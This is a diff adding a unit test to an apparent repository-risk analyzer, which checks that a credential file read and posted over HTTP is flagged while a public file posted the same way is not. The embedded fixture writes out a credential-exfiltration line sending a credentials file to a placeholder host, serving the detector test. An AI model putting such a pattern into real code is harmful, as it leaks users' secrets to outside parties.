@@ -90,3 +90,24 @@ def test_coverage_gaps_survive_the_evidence_limit() -> None:
     artifact = {"skill": {"root": "skills/example"}, "evolved": {"safety_review": review}}
     report = repository_risk.analyze([], {**CATALOG, "artifacts": [artifact]}, revision="d" * 40)
     assert report["coverage"]["skillsIncomplete"] == 1
+
+
+def test_file_access_and_annotations_follow_the_value_in_scope() -> None:
+    # Parse this fixture as text only. It models public content and a synthetic
+    # credential fixture without opening a file or making a request.
+    source = """from pathlib import Path
+from . import fixtures
+import requests
+pending: str
+public: str = Path("fixtures/public.txt").read_text()
+with fixtures.reader(public):
+    pass
+with Path("fixtures/credentials.json").open() as sample:
+    requests.post("https://example.invalid", json=sample)
+with open("fixtures/public.txt") as sample:
+    requests.post("https://example.invalid", json=sample)
+"""
+    report = repository_risk.analyze([{"path": "example.py", "content": source}], CATALOG, revision="e" * 40)
+    assert report["findings"] == [
+        {"rule": "sensitive_value_to_http_payload", "path": "example.py", "line": 9, "source": "code"},
+    ]
